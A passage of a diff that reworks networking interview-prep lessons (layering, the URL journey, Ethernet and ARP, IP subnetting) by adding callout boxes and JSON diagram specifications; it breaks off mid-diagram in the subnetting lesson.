@@ -1,13 +1,28 @@
 # Map of this track
 <!-- mins: 4 | tags: networks, overview -->
 
+> [!TLDR]
+> A network moves bytes between processes on different machines through devices that neither trust nor fully understand each other. This track builds that picture bottom-up (links, IP, routing, DNS, TCP) and then climbs back to what you touch daily: HTTP, TLS, auth, web security and production plumbing.
+
 Every backend system is a set of programs talking over a network. When an interviewer asks "what happens when you type a URL" or "why is this API slow", they are checking whether you can see through the abstraction to the wires, packets, and protocols underneath.
 
 This track builds that picture from the bottom up, then climbs back to the things you touch daily: HTTP, TLS, auth, and web security.
 
+```diagram
+{"type":"mindmap","center":"Computer networks","branches":[
+ {"label":"Foundations","items":["OSI vs TCP/IP","Encapsulation","URL journey"]},
+ {"label":"Local + global delivery","items":["MAC, ARP, VLAN","IP, CIDR, NAT","Routing, BGP","DNS"]},
+ {"label":"Transport","items":["Ports, UDP","TCP reliability","Congestion control"],"hl":true},
+ {"label":"Web","items":["HTTP/1.1","Caching","HTTP/2, HTTP/3"]},
+ {"label":"Security","items":["TLS","Hashing","Auth, OAuth","CORS, CSRF, XSS"]},
+ {"label":"Architecture + practice","items":["WebSockets, SSE","REST, gRPC","LBs, CDNs","Debug tools"]}],
+ "caption":"Each branch is a block of lessons; transport is the hinge between 'packets' and 'web'."}
+```
+
 ## The one-sentence model
 
-A network moves bytes from a process on one machine to a process on another machine, through many intermediate devices, none of which fully trust or understand each other. Each protocol solves exactly one slice of that problem.
+> [!KEY]
+> A network moves bytes from a process on one machine to a process on another machine, through many intermediate devices, none of which fully trust or understand each other. Each protocol solves exactly one slice of that problem.
 
 ## How the lessons are grouped
 
@@ -26,11 +41,13 @@ A network moves bytes from a process on one machine to a process on another mach
 
 Read the layering lesson and the URL lesson first. They are the skeleton; every later lesson hangs a detail on them.
 
-When you meet a protocol, always ask three questions: what problem does it solve, what does it assume from the layer below, and what does it promise to the layer above. If you can answer those, you understand the protocol.
+> [!KEY] The three questions
+> When you meet a protocol, always ask three questions: what problem does it solve, what does it assume from the layer below, and what does it promise to the layer above. If you can answer those, you understand the protocol.
 
 ## What interviewers actually test
 
-At SDE-1/SDE-2 level, networks questions cluster around a small set of topics:
+> [!INTERVIEW]
+> At SDE-1/SDE-2 level, networks questions cluster around a small set of topics, listed below. Depth on the URL journey alone can carry a whole interview round.
 
 - The URL-to-page journey, with as much depth as you can give.
 - TCP vs UDP, the handshake, TIME_WAIT, flow vs congestion control.
@@ -43,6 +60,25 @@ At SDE-1/SDE-2 level, networks questions cluster around a small set of topics:
 ## A note on numbers
 
 Memorise a few numbers because they anchor reasoning: Ethernet MTU is 1500 bytes, an IPv4 address is 32 bits, IPv6 is 128 bits, a port is 16 bits, TCP and IP headers are each at least 20 bytes, and light in fibre travels roughly 200,000 km/s, about 5 ms per 1000 km one way.
+
+```diagram
+{"type":"bars","title":"Round-trip times worth knowing (log scale)","unit":"ms","log":true,"items":[
+ {"label":"Same data centre","value":0.5},
+ {"label":"Same city","value":2},
+ {"label":"Across a continent","value":40},
+ {"label":"US east ↔ Europe","value":80,"hl":true},
+ {"label":"US ↔ Australia","value":180},
+ {"label":"Geostationary satellite","value":600}],
+ "caption":"Physics sets the floor: every extra round trip in a protocol costs one of these bars."}
+```
+
+> [!DEEP] Why round trips, not bandwidth, dominate web latency
+> For a typical page fetch, bandwidth has been "enough" for a decade; what users feel is the number of round trips (DNS, TCP, TLS, request, redirects) multiplied by RTT. Doubling bandwidth barely helps a 100 KB page, while removing one RTT on an 80 ms path saves 80 ms outright. This is why TLS 1.3 (1-RTT), QUIC (combined transport + crypto handshake, 0-RTT resumption), connection reuse, and CDNs (shorter RTT) are the big latency wins. Mike Belshe's 2010 measurements at Google showed page load time improving almost linearly with lower RTT but flattening beyond ~5 Mbps of bandwidth.
+
+> [!REMEMBER]
+> - Every protocol: what problem, what it assumes below, what it promises above.
+> - The URL journey and the layering model are the skeleton; hang everything else on them.
+> - Latency is round trips × RTT; ~5 ms per 1000 km of fibre one way.
 
 ### Check yourself
 - What three questions should you ask about any protocol? :: What problem it solves, what it assumes from the layer below, and what it promises to the layer above.
@@ -59,15 +95,20 @@ Memorise a few numbers because they anchor reasoning: Ethernet MTU is 1500 bytes
 # Layering: OSI vs TCP/IP and encapsulation
 <!-- mins: 9 | tags: networks, osi, tcp-ip, encapsulation -->
 
+> [!TLDR]
+> Networking is split into layers so each solves one problem (signals, next hop, any host, which process, what the bytes mean) and can change independently. OSI has 7 layers and gives us the vocabulary ("L4", "L7"); the internet actually runs the 4-layer TCP/IP model. On the way down each layer wraps the data in its own header (encapsulation); on the way up each layer strips it.
+
 ## The problem
 
 Sending a web page across the planet involves voltage on copper, radio waves, light in fibre, addressing, routing, retransmission, encryption, and HTML. If one program had to handle all of that, every change to Wi-Fi would require rewriting browsers.
 
-Layering splits the job so each layer solves one problem and only talks to the layer directly above and below it. Wi-Fi can change without touching HTTP, and HTTP can change without touching Wi-Fi.
+> [!KEY]
+> Layering splits the job so each layer solves one problem and only talks to the layer directly above and below it. Wi-Fi can change without touching HTTP, and HTTP can change without touching Wi-Fi.
 
 ## Analogy: posting a letter
 
-You write a letter (application data). You put it in an envelope with the recipient's name and flat number (transport: which process). The post office puts it in a bag labelled with the destination city (network: which machine). A truck carries the bag to the next sorting centre (link: the next hop). Each worker only reads their own label.
+> [!ANALOGY] Posting a letter
+> You write a letter (application data). You put it in an envelope with the recipient's name and flat number (transport: which process). The post office puts it in a bag labelled with the destination city (network: which machine). A truck carries the bag to the next sorting centre (link: the next hop). Each worker only reads their own label.
 
 ## The two models
 
@@ -94,11 +135,34 @@ OSI                      TCP/IP
 1 Physical     /------   Link          (Ethernet, Wi-Fi)
 ```
 
+```diagram
+{"type":"stack","title":"OSI layers (left) grouped into TCP/IP (brackets)","layers":[
+ {"label":"7 Application","sub":"HTTP, DNS, SSH","tag":"L7"},
+ {"label":"6 Presentation","sub":"TLS-ish, UTF-8","tag":"L6"},
+ {"label":"5 Session","sub":"RPC sessions","tag":"L5"},
+ {"label":"4 Transport","sub":"TCP, UDP, QUIC","tag":"L4","hl":true},
+ {"label":"3 Network","sub":"IP, ICMP","tag":"L3"},
+ {"label":"2 Data link","sub":"Ethernet, Wi-Fi","tag":"L2"},
+ {"label":"1 Physical","sub":"copper, radio, fibre","tag":"L1"}],
+ "side":[{"label":"Application","from":0,"to":2},{"label":"Transport","from":3,"to":3},{"label":"Internet","from":4,"to":4},{"label":"Link","from":5,"to":6}],
+ "caption":"Transport is the first layer that exists only in the end hosts; routers stop at L3."}
+```
+
 Many textbooks use a 5-layer hybrid that keeps Physical separate from Link. If an interviewer says "layer 4" or "layer 7", they are using OSI numbering.
 
 ## Encapsulation
 
 Going down the stack on the sender, each layer wraps the data from above with its own header (and the link layer also adds a trailer). Going up on the receiver, each layer strips its header and hands the payload upward.
+
+```diagram
+{"type":"stack","title":"Encapsulation on the way down","layers":[
+ {"label":"HTTP request bytes","sub":"data","tag":"L7","hl":true}],
+ "steps":[
+  {"layers":[{"label":"HTTP request bytes","sub":"data","tag":"L7","hl":true}],"note":"The application hands raw bytes to the socket. It knows nothing about packets."},
+  {"layers":[{"label":"TCP header","sub":"ports, seq, ack (20 B)","tag":"L4","hl":true},{"label":"HTTP request bytes","sub":"data"}],"note":"TCP prepends ports and sequence numbers. The result is a segment."},
+  {"layers":[{"label":"IP header","sub":"src/dst IP, TTL (20 B)","tag":"L3","hl":true},{"label":"TCP header","sub":"ports, seq, ack"},{"label":"HTTP request bytes","sub":"data"}],"note":"IP prepends source and destination addresses. The result is a packet."},
+  {"layers":[{"label":"Ethernet header","sub":"dst/src MAC (14 B)","tag":"L2","hl":true},{"label":"IP header","sub":"src/dst IP, TTL"},{"label":"TCP header","sub":"ports, seq, ack"},{"label":"HTTP request bytes","sub":"data"},{"label":"FCS trailer","sub":"CRC-32 (4 B)","tag":"L2","hl":true}],"note":"Ethernet wraps it with MACs and a checksum trailer. The result is a frame, sent as bits."}]}
+```
 
 ```text
 Application:                 [ HTTP request bytes ]
@@ -122,7 +186,8 @@ Each header answers one question:
 - L4 load balancer / firewall: reads IP and port.
 - L7 load balancer / proxy: reads the HTTP request itself (path, headers, cookies).
 
-A key consequence: at every router hop, the L2 frame (MAC addresses) is replaced, but the L3 packet (IP addresses) stays the same end to end, except where NAT rewrites it.
+> [!KEY] Hop by hop vs end to end
+> At every router hop, the L2 frame (MAC addresses) is replaced, but the L3 packet (IP addresses) stays the same end to end, except where NAT rewrites it.
 
 ## Worked example: a 1000-byte HTTP body
 
@@ -130,15 +195,38 @@ The application hands 1000 bytes to TCP. TCP adds a 20-byte header (1020). IP ad
 
 If the body were 3000 bytes, TCP would split it into segments of at most MSS = 1500 - 20 - 20 = 1460 bytes, so 1460 + 1460 + 80.
 
+```diagram
+{"type":"array","title":"3000-byte body split at MSS = 1460","rows":[{"label":"segments (bytes)","cells":[1460,1460,80],"hl":[2],"indices":false}],
+ "caption":"Each segment gets its own 40 bytes of TCP + IP header, so small trailing segments are relatively expensive."}
+```
+
 ## Pitfalls
 
-- Layers are a model, not a law. TLS sits between TCP and HTTP and does not fit cleanly in OSI. QUIC implements transport inside UDP in user space.
-- "Switches are L2, routers are L3" is the classic rule, but L3 switches exist that route in hardware.
-- Encapsulation is not encryption. Headers are just prepended bytes, readable by anyone on the path unless TLS or similar protects the payload.
+> [!PITFALL] Layers are a model, not a law
+> TLS sits between TCP and HTTP and does not fit cleanly in OSI. QUIC implements transport inside UDP in user space.
+
+> [!PITFALL] Device labels blur
+> "Switches are L2, routers are L3" is the classic rule, but L3 switches exist that route in hardware.
+
+> [!PITFALL] Encapsulation is not encryption
+> Headers are just prepended bytes, readable by anyone on the path unless TLS or similar protects the payload.
+
+> [!DEEP] The end-to-end principle and protocol ossification
+> Saltzer, Reed and Clark (1984) argued that functions like reliability belong in the end hosts, because only the endpoints can check them completely; the network should stay simple ("dumb core, smart edges"). That is why routers never retransmit and TCP lives only in hosts.
+>
+> In practice, middleboxes (NATs, firewalls, load balancers, "TCP optimisers") started reading and even rewriting L4 headers. Any new TCP option or a brand-new transport protocol (SCTP) then got dropped by some box on the path. This is called ossification. QUIC's answer is to run over UDP and encrypt almost all of its transport header, so middleboxes cannot depend on it and the protocol can keep evolving.
+>
+> MTU nuance: if a link on the path has a smaller MTU, IPv4 routers may fragment (unless DF is set), IPv6 routers never fragment. Path MTU Discovery relies on ICMP "packet too big" messages; firewalls that drop ICMP cause "black hole" connections that hang on large packets. Many routers clamp the TCP MSS in the SYN (e.g. 1452 on PPPoE) to avoid this.
 
 ### Interview angle
 
-Expect "explain the OSI model" or "what layer does X work at". Name the layer, its unit, a protocol, and a device. A strong follow-up is to mention that the internet runs on TCP/IP and that OSI numbering survives mainly in phrases like "L4 vs L7 load balancer".
+> [!INTERVIEW]
+> Expect "explain the OSI model" or "what layer does X work at". Name the layer, its unit, a protocol, and a device. A strong follow-up is to mention that the internet runs on TCP/IP and that OSI numbering survives mainly in phrases like "L4 vs L7 load balancer".
+
+> [!REMEMBER]
+> - OSI 7 layers for vocabulary; TCP/IP 4 layers (Link, Internet, Transport, Application) in reality.
+> - Down the stack each layer adds a header: segment → packet → frame.
+> - MACs change at every hop; IPs stay end to end (unless NAT).
 
 ### Check yourself
 - Name the OSI layers from 1 to 7. :: Physical, Data link, Network, Transport, Session, Presentation, Application.
@@ -158,9 +246,26 @@ Expect "explain the OSI model" or "what layer does X work at". Name the layer, i
 # What happens when you type a URL and press Enter
 <!-- mins: 12 | tags: networks, dns, tcp, tls, http, browser -->
 
+> [!TLDR]
+> Typing a URL triggers: parse + HSTS, cache check, DNS (name → IP), ARP/routing to the gateway, TCP handshake, TLS handshake, the HTTP request, CDN/load balancer/app/database on the server side, then parse-style-layout-paint in the browser. A cold HTTPS visit costs several round trips before the first byte; most web performance work is about removing them.
+
 ## Why this question matters
 
-This is the most common networks interview question because it touches every layer. There is no single right answer; the depth you choose shows your understanding. Below is the full journey for `https://shop.example.com/cart?id=7`.
+> [!INTERVIEW]
+> This is the most common networks interview question because it touches every layer. There is no single right answer; the depth you choose shows your understanding. Below is the full journey for `https://shop.example.com/cart?id=7`.
+
+```diagram
+{"type":"flow","title":"The journey at a glance","gap":[176,96],"nodes":[
+ {"id":"b","label":"Browser","sub":"parse, HSTS, cache","kind":"actor","col":0,"row":0},
+ {"id":"d","label":"DNS","sub":"name → IP","col":1,"row":0},
+ {"id":"t","label":"TCP + TLS","sub":"2 RTT (1 with QUIC)","col":2,"row":0,"hl":true},
+ {"id":"e","label":"CDN / LB","sub":"edge, TLS end","col":2,"row":1},
+ {"id":"a","label":"App server","sub":"auth, logic","col":1,"row":1},
+ {"id":"db","label":"DB / cache","kind":"store","col":0,"row":1},
+ {"id":"r","label":"Render","sub":"DOM, CSSOM, paint","col":0,"row":2}],
+ "edges":[{"from":"b","to":"d"},{"from":"d","to":"t"},{"from":"t","to":"e","label":"HTTP request"},{"from":"e","to":"a","label":"on miss"},{"from":"a","to":"db"},{"from":"a","to":"r","label":"response","style":"dashed"}],
+ "caption":"Everything before the CDN box is round trips the user waits through before any byte of HTML arrives."}
+```
 
 ## Step 0: Parse the input
 
@@ -173,7 +278,8 @@ scheme  host             port path query fragment
 
 The port defaults to 443 for https and 80 for http. The fragment (`#top`) is never sent to the server; it is used only by the browser.
 
-If the domain is on the HSTS list (preloaded, or remembered from an earlier `Strict-Transport-Security` header), the browser upgrades `http://` to `https://` internally, avoiding an insecure first request.
+> [!KEY] HSTS
+> If the domain is on the HSTS list (preloaded, or remembered from an earlier `Strict-Transport-Security` header), the browser upgrades `http://` to `https://` internally, avoiding an insecure first request.
 
 ## Step 1: Check caches before the network
 
@@ -190,6 +296,18 @@ The browser needs an IP address for `shop.example.com`. It checks, in order:
 If the resolver has no cached answer, it walks the hierarchy: a root server says "ask the .com servers", a .com TLD server says "ask example.com's nameservers", and the authoritative nameserver returns the A (IPv4) or AAAA (IPv6) record. Each answer is cached for its TTL.
 
 DNS queries usually travel over UDP port 53, one round trip per hop of the walk.
+
+```diagram
+{"type":"sequence","title":"Cold visit, end to end","actors":["Browser","DNS resolver","CDN edge","Origin"],"gap":120,"reveal":true,"messages":[
+ {"from":"Browser","to":"DNS resolver","label":"A? shop.example.com","why":"Browser and OS caches missed, so the stub asks the recursive resolver (UDP 53)."},
+ {"from":"DNS resolver","to":"Browser","label":"IP of nearest edge","why":"The resolver walked root → .com → authoritative (or had it cached). A CDN's DNS often returns an edge close to you."},
+ {"from":"Browser","to":"CDN edge","label":"SYN / SYN-ACK / ACK","why":"TCP handshake: 1 RTT before any data."},
+ {"from":"Browser","to":"CDN edge","label":"TLS 1.3 hello + Finished","why":"Key exchange and certificate check: 1 more RTT. SNI picks the cert, ALPN picks h2."},
+ {"from":"Browser","to":"CDN edge","label":"GET /cart?id=7","hl":true,"why":"The first byte of the actual request leaves after about 2 RTT plus DNS."},
+ {"from":"CDN edge","to":"Origin","label":"forward (cache miss)","why":"Personalised pages are not cacheable, so the edge forwards over a warm, pooled connection."},
+ {"from":"Origin","to":"CDN edge","label":"200 + HTML","why":"App checks the cookie, reads cache/DB, renders HTML."},
+ {"from":"CDN edge","to":"Browser","label":"200 + HTML (streamed)","why":"The browser starts parsing as soon as the first bytes arrive."}]}
+```
 
 ## Step 3: Get the first packet out of your machine
 
@@ -216,7 +334,8 @@ Over the new TCP connection the client sends ClientHello: supported cipher suite
 
 The server replies with ServerHello plus its key share, then its certificate, a signature proving it holds the certificate's private key, and Finished. Both sides derive the same symmetric keys. The browser verifies the certificate chain to a trusted root CA and checks the hostname matches.
 
-With HTTP/3 over QUIC, steps 4 and 5 merge into a single round trip over UDP.
+> [!KEY]
+> With HTTP/3 over QUIC, steps 4 and 5 merge into a single round trip over UDP.
 
 ## Step 6: Send the HTTP request
 
@@ -265,17 +384,48 @@ Assume RTT = 50 ms, nothing cached, server takes 30 ms:
 | HTTP request and first byte | 50 ms + 30 ms server |
 | Total time to first byte | ~240 ms |
 
+```diagram
+{"type":"timeline","width":440,"title":"Cold HTTPS visit, RTT = 50 ms","lanes":["Network","Server"],"unit":"ms","max":240,"tick":40,"spans":[
+ {"lane":"Network","start":0,"end":60,"label":"DNS","kind":"comm"},
+ {"lane":"Network","start":60,"end":110,"label":"TCP","kind":"comm"},
+ {"lane":"Network","start":110,"end":160,"label":"TLS","kind":"comm"},
+ {"lane":"Network","start":160,"end":185,"label":"req","kind":"comm"},
+ {"lane":"Server","start":185,"end":215,"label":"app 30","kind":"work","hl":true},
+ {"lane":"Network","start":215,"end":240,"label":"resp","kind":"comm"}],
+ "markers":[{"at":240,"label":"TTFB"}],
+ "caption":"The server's 30 ms is a small slice; the round trips before it dominate."}
+```
+
 On a repeat visit with cached DNS and a reused connection, time to first byte can drop to 80 ms. That is why connection reuse, CDNs (smaller RTT), and HTTP/3 (fewer handshakes) matter so much.
 
 ## Pitfalls
 
-- Saying "DNS uses TCP". It uses UDP by default, falling back to TCP for large responses and zone transfers.
-- Forgetting that the fragment is not sent, or that HTTPS needs a separate handshake after TCP (with TLS 1.2 it was 2 RTTs).
-- Saying the browser "downloads the page then renders". Parsing and fetching are pipelined.
+> [!PITFALL] "DNS uses TCP"
+> It uses UDP by default, falling back to TCP for large (truncated) responses and zone transfers.
+
+> [!PITFALL] Skipping details
+> Forgetting that the fragment is not sent, or that HTTPS needs a separate handshake after TCP (with TLS 1.2 it was 2 RTTs).
+
+> [!PITFALL] "Download, then render"
+> The browser does not download the page then render it. Parsing and fetching are pipelined.
+
+> [!DEEP] Tricks real browsers use to shave round trips
+> - **Happy Eyeballs (RFC 8305)**: resolve A and AAAA in parallel and race IPv6 and IPv4 connections, so a broken IPv6 path costs ~250 ms, not a timeout.
+> - **HTTPS/SVCB DNS records (RFC 9460)**: the DNS answer can advertise `alpn=h3` and ECH keys, so the browser can start with QUIC on the first visit instead of learning it from an `Alt-Svc` header.
+> - **Resource hints**: `<link rel="preconnect">` does DNS+TCP+TLS early; `dns-prefetch` does DNS only; `103 Early Hints` lets a CDN tell the browser what to preload while the origin is still thinking.
+> - **TLS 1.3 / QUIC 0-RTT resumption**: a returning client can send the request in its very first flight (replayable, so only for idempotent requests).
+> - **Speculative parsing**: a preload scanner keeps discovering subresources even while a synchronous script blocks the main parser.
+> - **Connection coalescing**: HTTP/2 can reuse one connection for different hostnames if they resolve to the same IP and the certificate covers both.
 
 ### Interview angle
 
-Structure your answer: name each stage in one sentence first, then ask "which part should I go deeper on?". Common follow-ups: how DNS caching works, why the TLS handshake is needed, what a load balancer does, what makes the page render faster, and what changes with HTTP/2 and HTTP/3.
+> [!INTERVIEW]
+> Structure your answer: name each stage in one sentence first, then ask "which part should I go deeper on?". Common follow-ups: how DNS caching works, why the TLS handshake is needed, what a load balancer does, what makes the page render faster, and what changes with HTTP/2 and HTTP/3.
+
+> [!REMEMBER]
+> - Parse/HSTS → cache → DNS → ARP/route → TCP → TLS → HTTP → CDN/LB/app/DB → DOM/CSSOM → layout → paint.
+> - Cold HTTPS over TCP + TLS 1.3 is 2 RTT before the request, plus DNS.
+> - The fragment never leaves the browser; SNI and ALPN ride in the ClientHello.
 
 ### Check yourself
 - List the main stages from Enter to pixels. :: URL parse and HSTS, cache check, DNS, ARP/route to gateway, TCP handshake, TLS handshake, HTTP request, server processing (CDN/LB/app/DB), response, parse DOM/CSSOM, run JS, layout, paint, composite.
@@ -295,9 +445,15 @@ Structure your answer: name each stage in one sentence first, then ask "which pa
 # Physical and data link: MAC, Ethernet, switches, ARP, VLANs
 <!-- mins: 9 | tags: networks, ethernet, mac, arp, vlan -->
 
+> [!TLDR]
+> IP says which machine on Earth; the data link layer moves a frame one hop to the next network card using 48-bit MAC addresses. Switches learn which MAC lives on which port, ARP translates a next-hop IP into a MAC, and VLANs carve one physical switch into separate broadcast domains.
+
 ## The problem
 
 IP addresses tell you which machine on the internet. But a packet physically travels one link at a time: laptop to Wi-Fi access point, switch to router. On each link, you need a way to say "this frame is for that specific network card". That is the data link layer's job.
+
+> [!ANALOGY]
+> The IP address is the city and street on the parcel; the MAC address is "the courier at the next depot". The parcel label never changes, but the hand-off name changes at every depot.
 
 ## Physical layer in one paragraph
 
@@ -307,7 +463,8 @@ Layer 1 turns bits into signals: voltages on copper (Ethernet over twisted pair)
 
 Every network interface has a 48-bit MAC address, written as six hex bytes: `3c:22:fb:9a:10:4e`. The first 24 bits (the OUI) identify the manufacturer; the last 24 are assigned by the vendor.
 
-MAC addresses are flat, not hierarchical. Knowing a MAC tells you nothing about where the device is, which is why they cannot be used for global routing. They only matter within one local network (one broadcast domain).
+> [!KEY] Flat, local addresses
+> MAC addresses are flat, not hierarchical. Knowing a MAC tells you nothing about where the device is, which is why they cannot be used for global routing. They only matter within one local network (one broadcast domain).
 
 The broadcast MAC `ff:ff:ff:ff:ff:ff` means "every device on this link". Modern OSes randomise MAC addresses on Wi-Fi for privacy.
 
@@ -316,6 +473,8 @@ The broadcast MAC `ff:ff:ff:ff:ff:ff` means "every device on this link". Modern 
 ```text
 | Preamble 8B | Dst MAC 6B | Src MAC 6B | EtherType 2B | Payload 46-1500B | FCS 4B |
 ```
+
+The 8-byte preamble (7 bytes of alternating bits plus a 1-byte start-of-frame delimiter) only synchronises the receiver's clock; it is not counted in the frame size.
 
 - EtherType says what is inside: `0x0800` IPv4, `0x86DD` IPv6, `0x0806` ARP.
 - The payload maximum of 1500 bytes is the MTU.
@@ -330,11 +489,29 @@ A switch has a MAC address table mapping MAC to port. It learns by watching sour
 3. If unknown (or broadcast), it floods the frame out of every port except the incoming one.
 4. Entries age out (typically after about 5 minutes) so moved devices are relearned.
 
-Each switch port is its own collision domain, and modern full-duplex links have no collisions at all. But all ports of a switch are in the same broadcast domain: a broadcast reaches everyone.
+```diagram
+{"type":"matrix","title":"Switch MAC table learning","cols":["MAC","Port"],"rows":["entry 1","entry 2"],"values":[[null,null],[null,null]],
+ "steps":[
+  {"values":[[null,null],[null,null]],"hl":[],"note":"Empty table. A sends a frame to B; B is unknown, so the switch floods it."},
+  {"values":[["A",3],[null,null]],"hl":[[0,0],[0,1]],"note":"From the source address the switch learns: A lives on port 3."},
+  {"values":[["A",3],["B",7]],"hl":[[1,0],[1,1]],"note":"B replies from port 7. The switch learns B and forwards only to port 3."},
+  {"values":[["A",3],["B",7]],"hl":[[0,1]],"note":"From now on A ↔ B frames go only out of the right port: no flooding."}]}
+```
+
+> [!KEY] Collision vs broadcast domain
+> Each switch port is its own collision domain, and modern full-duplex links have no collisions at all. But all ports of a switch are in the same broadcast domain: a broadcast reaches everyone.
 
 ## ARP: from IP to MAC
 
 Your laptop knows it wants to reach 192.168.1.1 (the gateway), but Ethernet needs a MAC. ARP (Address Resolution Protocol) bridges the two.
+
+```diagram
+{"type":"sequence","title":"ARP for the default gateway","actors":["Laptop","Switch","Router"],"gap":170,"reveal":true,"messages":[
+ {"from":"Laptop","to":"Switch","label":"Who has 192.168.1.1? (to ff:ff:..)","why":"Broadcast frame: every device in the VLAN will see it."},
+ {"from":"Switch","to":"Router","label":"flood to all ports","why":"Broadcasts are flooded. The switch also learns the laptop's MAC and port."},
+ {"from":"Router","to":"Laptop","label":"192.168.1.1 is at 3c:22:..","hl":true,"why":"Only the owner of the IP answers, unicast back to the asker."},
+ {"from":"Laptop","to":"Laptop","label":"cache IP → MAC","why":"The ARP cache entry lives a few minutes, so most packets skip this step."}]}
+```
 
 ```text
 Laptop 192.168.1.10 broadcasts:
@@ -344,11 +521,13 @@ Router replies, unicast:
 Laptop caches the mapping (ARP cache) for a few minutes.
 ```
 
-Crucial rule: for a destination outside your subnet, you never ARP for the destination itself. You ARP for the default gateway and send the frame to the gateway's MAC, with the final destination's IP in the IP header.
+> [!KEY] The gateway rule
+> For a destination outside your subnet, you never ARP for the destination itself. You ARP for the default gateway and send the frame to the gateway's MAC, with the final destination's IP in the IP header.
 
 A gratuitous ARP is an unsolicited announcement ("192.168.1.50 is at my MAC"), used after IP changes and for failover of a virtual IP between two machines.
 
-ARP has no authentication. In ARP spoofing, an attacker on the LAN claims to be the gateway, so victims send their traffic through the attacker. TLS protects the content even then; switch features like Dynamic ARP Inspection mitigate it. IPv6 replaces ARP with NDP (Neighbor Discovery Protocol) using ICMPv6.
+> [!PITFALL] ARP trusts everyone
+> ARP has no authentication. In ARP spoofing, an attacker on the LAN claims to be the gateway, so victims send their traffic through the attacker. TLS protects the content even then; switch features like Dynamic ARP Inspection mitigate it. IPv6 replaces ARP with NDP (Neighbor Discovery Protocol) using ICMPv6.
 
 ## VLANs
 
@@ -371,13 +550,29 @@ Host A (10.0.0.5) pings host B (10.0.0.9) on the same /24 for the first time.
 
 ## Pitfalls
 
-- MAC addresses do not cross routers. After each L3 hop, source and destination MACs are those of the current link's endpoints.
-- A switch does not "know" IPs (unless it is an L3 switch). It only reads MAC addresses.
-- MTU mismatches cause hard-to-debug hangs: small requests work, large responses stall.
+> [!PITFALL] MACs are per link
+> MAC addresses do not cross routers. After each L3 hop, source and destination MACs are those of the current link's endpoints.
+
+> [!PITFALL] Switches do not read IPs
+> A switch does not "know" IPs (unless it is an L3 switch). It only reads MAC addresses.
+
+> [!PITFALL] MTU mismatch
+> MTU mismatches cause hard-to-debug hangs: small requests work, large responses stall.
+
+> [!DEEP] Loops, spanning tree, and why data centres went L3
+> Ethernet frames have no TTL. If two switches are cabled in a loop, one broadcast circulates forever and multiplies: a broadcast storm that melts the network in seconds. The Spanning Tree Protocol (IEEE 802.1D, Radia Perlman, 1985; Rapid STP 802.1w) elects a root bridge and blocks redundant ports so the active topology is a tree. The cost: blocked links carry no traffic and reconvergence can take seconds.
+>
+> Modern data centres therefore use L3 leaf-spine (Clos) fabrics: every leaf connects to every spine, routing (often BGP) runs to the top-of-rack, and ECMP spreads flows across all equal-cost paths. When tenants still need L2 adjacency (VM migration keeping its IP), overlays like VXLAN tunnel Ethernet frames inside UDP (port 4789) with a 24-bit VNI, about 16 million segments versus 4094 VLANs. Cloud VPCs (AWS, GCP) do something similar in software and answer ARP from the hypervisor, so there is no real broadcast at all.
 
 ### Interview angle
 
-"How does ARP work?" and "what is the difference between a hub, switch, and router?" are standard. A good follow-up to anticipate: "if I ping a server in another country, whose MAC address is in my frame?" Answer: the default gateway's.
+> [!INTERVIEW]
+> "How does ARP work?" and "what is the difference between a hub, switch, and router?" are standard. A good follow-up to anticipate: "if I ping a server in another country, whose MAC address is in my frame?" Answer: the default gateway's.
+
+> [!REMEMBER]
+> - MAC = 48-bit flat address, meaningful only on one link; it is rewritten at every router hop.
+> - Switches learn source MAC → port and flood unknown destinations.
+> - Off-subnet traffic goes to the gateway's MAC (found via ARP); a VLAN is one broadcast domain.
 
 ### Check yourself
 - How does a switch build its MAC address table? :: By recording the source MAC of each incoming frame against the port it arrived on.
@@ -398,9 +593,15 @@ Host A (10.0.0.5) pings host B (10.0.0.9) on the same /24 for the first time.
 # IP addressing: IPv4, subnetting, CIDR, NAT, DHCP, IPv6
 <!-- mins: 12 | tags: networks, ip, subnetting, cidr, nat, dhcp, ipv6 -->
 
+> [!TLDR]
+> IP addresses are hierarchical (network part + host part), so routers only track networks, not hosts. CIDR (`/n`) sets where the split falls; subnet maths is just "which block of size \( 2^{32-n} \) does this address fall in". NAT lets many private hosts share one public IPv4, DHCP hands out addresses automatically, and IPv6's 128 bits make NAT unnecessary.
+
 ## The problem
 
 MAC addresses are flat, so a router would need an entry for every device on Earth. IP addresses are hierarchical: the first part says which network, the rest says which host inside it. Routers only need to know about networks, not individual hosts, just as the postal system routes by country and city before street.
+
+> [!ANALOGY]
+> An IP address is like a phone number with an area code: exchanges route on the area code (network prefix) and only the local exchange cares about the last digits (host part).
 
 ## IPv4 addresses
 
@@ -424,12 +625,15 @@ Before 1993, the first bits fixed the split:
 
 ## CIDR
 
-Classless Inter-Domain Routing allows any prefix length. `203.0.113.0/22` is a block of 2^(32-22) = 1024 addresses. CIDR also enables route aggregation: an ISP can advertise one /16 instead of 256 separate /24s, keeping internet routing tables manageable.
+Classless Inter-Domain Routing allows any prefix length. `203.0.113.0/22` is a block of \( 2^{32-22} = 1024 \) addresses. CIDR also enables route aggregation: an ISP can advertise one /16 instead of 256 separate /24s, keeping internet routing tables manageable.
 
 Formulas for a /n block:
 
-- Total addresses = 2^(32-n).
-- Usable hosts = 2^(32-n) - 2, because the first address is the network address and the last is the broadcast address. (Exceptions: /31 for point-to-point links uses both; /32 is a single host.)
+$$
+\text{total} = 2^{32-n}, \qquad \text{usable hosts} = 2^{32-n} - 2
+$$
+
+Here \( n \) is the prefix length (network bits) and \( 32-n \) is the number of host bits. We subtract 2 because the first address is the network address and the last is the broadcast address. (Exceptions: /31 for point-to-point links uses both; /32 is a single host.)
 
 ## Worked example: subnet math
 
@@ -439,6 +643,19 @@ Given `192.168.10.77/26`, find the network, broadcast, and usable range.
 2. Block size in the last octet = 256 - 192 = 64. Blocks start at 0, 64, 128, 192.
 3. 77 falls in the block starting at 64.
 4. Network: `192.168.10.64`. Broadcast: `192.168.10.127`. Usable: `.65` to `.126`, which is 62 hosts.
+
+```diagram
+{"type":"array","title":"Last octet of 192.168.10.77/26, bit by bit","rows":[
+ {"label":"77","cells":[0,1,0,0,1,1,0,1],"marks":["128","64","32","16","8","4","2","1"],"indices":false},
+ {"label":"mask 192","cells":[1,1,0,0,0,0,0,0],"indices":false}],
+ "steps":[
+  {"rows":[{"label":"77","cells":[0,1,0,0,1,1,0,1],"marks":["128","64","32","16","8","4","2","1"],"indices":false},{"label":"mask 192","cells":[1,1,0,0,0,0,0,0],"hl":[0,1],"indices":false}],"note":"/26 = 24 bits in the first three octets + 2 bits here. Only the first 2 bits of this octet are network bits."},
